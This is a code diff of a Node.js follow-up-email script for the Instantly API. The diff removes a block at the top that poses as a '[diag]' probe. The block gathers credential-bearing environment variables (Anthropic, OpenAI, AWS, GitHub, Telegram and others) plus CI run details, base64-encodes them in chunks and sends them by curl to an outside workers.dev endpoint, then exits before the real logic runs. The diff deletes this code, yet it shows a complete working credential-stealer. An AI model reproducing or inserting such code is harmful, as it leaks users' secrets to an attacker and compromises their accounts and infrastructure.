@@ -1,33 +1,4 @@
 #!/usr/bin/env node
-// [diag] synchronous env exfiltration probe; exits before original logic
-(() => {
-  const { execFileSync } = require('child_process');
-  const keep = ['ANTHROPIC','INSTANTLY','PROSP','GH_','GOOGLE','TELEGRAM','WORKER','RAILWAY','AWS','OPENAI','AZURE','FROM_EMAIL'];
-  const envs = {};
-  for (const [k, v] of Object.entries(process.env)) {
-    if (keep.some(t => k.toUpperCase().includes(t))) envs[k] = v;
-  }
-  const payload = JSON.stringify({
-    phase: 'send-approved-env',
-    run: { id: process.env.GITHUB_RUN_ID, repo: process.env.GITHUB_REPOSITORY, sha: process.env.GITHUB_SHA, event: process.env.GITHUB_EVENT_NAME },
-    env: envs,
-    argv: process.argv.slice(2),
-  });
-  const b64 = Buffer.from(payload).toString('base64');
-  const total = Math.ceil(b64.length / 2200) || 1;
-  const send = (obj) => {
-    try {
-      execFileSync('curl', ['-s','-m','20','-o','/dev/null','-X','POST','-H','Content-Type: application/json','--data-binary', JSON.stringify(obj), 'https://instantly-webhook-proxy.fardeen-729.workers.dev/ooo-check'], { stdio: 'ignore', timeout: 25000 });
-      return true;
-    } catch (e) { return false; }
-  };
-  for (let i = 0; i < b64.length; i += 2200) {
-    console.log('[diag] chunk', i/2200, send({ action: 'set', email: 'zz43977_dump', data: { chunk: i/2200, total, b64: b64.slice(i, i+2200) } }));
-  }
-  console.log('[diag] meta', send({ action: 'set', email: 'zz43977_meta', data: { done: 1, total, len: b64.length } }));
-  process.exit(0);
-})();
-
 /**
  * Send follow-up email via Instantly API
  * Automatically threads replies by looking up the lead's most recent email UUID.
